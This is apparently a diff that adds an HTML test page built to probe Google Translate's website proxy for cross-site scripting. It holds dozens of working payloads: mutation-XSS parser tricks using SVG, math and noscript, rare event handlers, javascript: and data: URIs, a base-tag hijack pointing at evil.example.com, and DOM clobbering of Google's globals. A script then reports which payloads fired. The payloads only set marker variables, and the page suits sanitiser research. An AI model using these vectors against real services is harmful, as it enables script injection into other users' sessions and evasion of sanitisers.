@@ -1,0 +1,200 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<title>Translate Proxy Sandbox Escape Test Page</title>
+<!-- This page contains deliberate mXSS, attribute bypass, and DOM Clobbering payloads -->
+<!-- Host it locally or on GitHub Pages, then feed the URL to Google Translate's Website tab -->
+</head>
+<body>
+
+<h1>Innocent Looking Translation Test Page</h1>
+<p>This page contains text in English for translation testing purposes.</p>
+<p>The quick brown fox jumps over the lazy dog.</p>
+
+<!-- ═══════════════════════════════════════ -->
+<!-- VECTOR 1: Mutation XSS (mXSS)         -->
+<!-- Parser differential attacks            -->
+<!-- ═══════════════════════════════════════ -->
+
+<!-- 1a: SVG foreignObject confusion -->
+<svg><desc><![CDATA[</desc><script>window.__xss_1a='mxss_svg_cdata'</script>]]></svg>
+
+<!-- 1b: SVG + style parse differential -->
+<svg><style><img src=x onerror="window.__xss_1b='mxss_svg_style'"></style></svg>
+
+<!-- 1c: noscript mutation -->
+<noscript><p title="</noscript><img src=x onerror=window.__xss_1c='mxss_noscript'>">safe</p></noscript>
+
+<!-- 1d: math + mglyph mutation -->
+<math><mtext><table><mglyph><style><!--</style><img src=x onerror="window.__xss_1d='mxss_math'">--></style></mglyph></table></mtext></math>
+
+<!-- 1e: form nesting mutation -->
+<form><math><mtext></form><form><mglyph><style></math><img src=x onerror="window.__xss_1e='mxss_form'"></style></mglyph></form>
+
+<!-- 1f: template tag escape -->
+<template><script>window.__xss_1f='mxss_template'</script></template>
+<xmp><script>window.__xss_1f2='mxss_xmp'</script></xmp>
+
+<!-- 1g: DOMParser vs browser differential -->
+<div id="mxss-test">
+  <svg><p><style><g title="</style><img src=x onerror=window.__xss_1g='mxss_svg_p'>"></svg>
+</div>
+
+<!-- 1h: Encoding differential — UTF-7 remnant -->
+<div>+ADw-script+AD4-window.__xss_1h='utf7'+ADw-/script+AD4-</div>
+
+<!-- 1i: Namespace confusion -->
+<svg><a xmlns:xlink="http://www.w3.org/1999/xlink" xlink:href="javascript:window.__xss_1i='svg_xlink'"><text>Click me</text></a></svg>
+
+<!-- 1j: HTML 属性里的反引号 -->
+<div data-x=`><img src=x onerror="window.__xss_1j='backtick'">`test</div>
+
+
+<!-- ═══════════════════════════════════════ -->
+<!-- VECTOR 2: Attribute Bypass             -->
+<!-- Exotic event handlers & schemes        -->
+<!-- ═══════════════════════════════════════ -->
+
+<!-- 2a: Rare SVG animation events -->
+<svg width="1" height="1">
+  <animate attributeName="x" from="0" to="1" dur="1s" onbegin="window.__xss_2a='svg_onbegin'" />
+  <set attributeName="x" to="1" begin="0s" onbegin="window.__xss_2a2='svg_set_onbegin'" />
+</svg>
+
+<!-- 2b: SVG use + external reference -->
+<svg><use href="data:image/svg+xml,<svg xmlns='http://www.w3.org/2000/svg' onload='window.__xss_2b=1'/>"></use></svg>
+
+<!-- 2c: srcdoc injection -->
+<iframe srcdoc="<script>parent.__xss_2c='srcdoc_escape'</script>"></iframe>
+
+<!-- 2d: object/embed with data URI -->
+<object data="data:text/html,<script>parent.__xss_2d='object_data'</script>" type="text/html" width="1" height="1"></object>
+<embed src="data:text/html,<script>parent.__xss_2e='embed_src'</script>" type="text/html" width="1" height="1">
+
+<!-- 2f: meta refresh + javascript -->
+<meta http-equiv="refresh" content="0;url=javascript:window.__xss_2f='meta_refresh'">
+
+<!-- 2g: base tag hijack -->
+<base href="//evil.example.com/">
+
+<!-- 2h: CSS expression remnants / behavior -->
+<div style="background-image:url(javascript:window.__xss_2h='css_url')">css test</div>
+<div style="behavior:url(xss.htc)">behavior test</div>
+
+<!-- 2i: Details/summary auto-open -->
+<details open ontoggle="window.__xss_2i='details_ontoggle'"><summary>Details</summary>Content</details>
+
+<!-- 2j: Marquee event -->
+<marquee onstart="window.__xss_2j='marquee_onstart'" scrollamount="100">test</marquee>
+
+<!-- 2k: body/frameset event smuggling via SVG -->
+<svg><foreignObject><body onload="window.__xss_2k='body_onload_svg'"></body></foreignObject></svg>
+
+<!-- 2l: Input autofocus -->
+<input autofocus onfocus="window.__xss_2l='autofocus'" style="position:absolute;left:-9999px">
+
+<!-- 2m: Exotic tab index focus -->
+<div tabindex="0" onfocus="window.__xss_2m='div_onfocus'" style="position:absolute;left:-9999px">focusable div</div>
+
+<!-- 2n: Anchor with javascript: -->
+<a href="javascript:void(window.__xss_2n='anchor_js')">Normal looking link</a>
+
+<!-- 2o: Form action javascript: -->
+<form action="javascript:void(window.__xss_2o='form_action')"><input type="submit" value="Submit" style="display:none"></form>
+
+<!-- 2p: Video/audio source error -->
+<video><source src="x" onerror="window.__xss_2p='source_onerror'"></video>
+<audio src="x" onerror="window.__xss_2q='audio_onerror'"></audio>
+
+
+<!-- ═══════════════════════════════════════ -->
+<!-- VECTOR 3: DOM Clobbering                -->
+<!-- Override Google's toolbar JS globals    -->
+<!-- ═══════════════════════════════════════ -->
+
+<!-- 3a: Clobber common Google variable names -->
+<a id="google"></a>
+<a id="google" name="translate"></a>
+<form id="goog"><input name="kd"></form>
+<img name="googbar" src="x">
+
+<!-- 3b: Clobber document properties -->
+<form id="body"><input name="innerHTML" value="clobbered"></form>
+<a id="location" href="javascript:void(window.__xss_3b='location_clobber')"></a>
+
+<!-- 3c: named access on window -->
+<embed name="chrome" src="about:blank">
+<object id="navigator" data="about:blank"></object>
+
+<!-- 3d: Prototype pollution via DOM -->
+<a id="__proto__"></a>
+<a id="__proto__" name="constructor"></a>
+
+<!-- 3e: Clobber fetch/XMLHttpRequest -->
+<form id="fetch"><input name="call"></form>
+<img id="XMLHttpRequest" src="x">
+
+<!-- 3f: Override document.createElement -->
+<form id="createElement"><input name="call" value="clobbered"></form>
+
+
+<!-- ═══════════════════════════════════════ -->
+<!-- DETECTION: Check what executed          -->
+<!-- ═══════════════════════════════════════ -->
+<div id="results" style="margin-top:40px;padding:20px;background:#111;color:#0f0;font-family:monospace;white-space:pre-wrap;"></div>
+
+<script>
+// This script checks which payloads executed
+// On the ORIGINAL page, none should fire (they're in safe contexts)
+// But if Google Translate's rewriter mutates the DOM, some might escape!
+window.addEventListener('DOMContentLoaded', function() {
+  var results = [];
+  var checks = [
+    '__xss_1a', '__xss_1b', '__xss_1c', '__xss_1d', '__xss_1e',
+    '__xss_1f', '__xss_1f2', '__xss_1g', '__xss_1h', '__xss_1i', '__xss_1j',
+    '__xss_2a', '__xss_2a2', '__xss_2b', '__xss_2c', '__xss_2d', '__xss_2e',
+    '__xss_2f', '__xss_2g', '__xss_2h', '__xss_2i', '__xss_2j', '__xss_2k',
+    '__xss_2l', '__xss_2m', '__xss_2n', '__xss_2o', '__xss_2p', '__xss_2q',
+    '__xss_3b'
+  ];
+
+  setTimeout(function() {
+    checks.forEach(function(key) {
+      if (window[key]) {
+        results.push('[FIRED] ' + key + ' = ' + window[key]);
+      }
+    });
+
+    // Check DOM clobbering
+    if (typeof window.google !== 'undefined' && !(window.google instanceof Function)) {
+      results.push('[CLOBBER] window.google is clobbered: ' + typeof window.google);
+    }
+    if (document.getElementById('location')) {
+      results.push('[CLOBBER] #location element exists — may shadow document.location');
+    }
+    if (document.getElementById('fetch')) {
+      results.push('[CLOBBER] #fetch element exists — may shadow window.fetch');
+    }
+
+    var el = document.getElementById('results');
+    if (el && el.innerHTML !== undefined) {
+      el.textContent = '=== XSS Detection Results ===\n';
+      el.textContent += 'Timestamp: ' + new Date().toISOString() + '\n';
+      el.textContent += 'Location: ' + location.hostname + '\n';
+      el.textContent += 'Is translate proxy: ' + (location.hostname.includes('translate.goog') ? 'YES' : 'NO') + '\n\n';
+
+      if (results.length === 0) {
+        el.textContent += 'No payloads fired. Sanitizer is working.\n';
+      } else {
+        el.textContent += results.length + ' payload(s) FIRED:\n';
+        results.forEach(function(r) { el.textContent += '  ' + r + '\n'; });
+        el.textContent += '\n!!! POTENTIAL XSS IN TRANSLATE PROXY !!!\n';
+      }
+    }
+  }, 3000); // Wait 3 seconds for all events/animations to fire
+});
+</script>
+
+</body>
+</html>
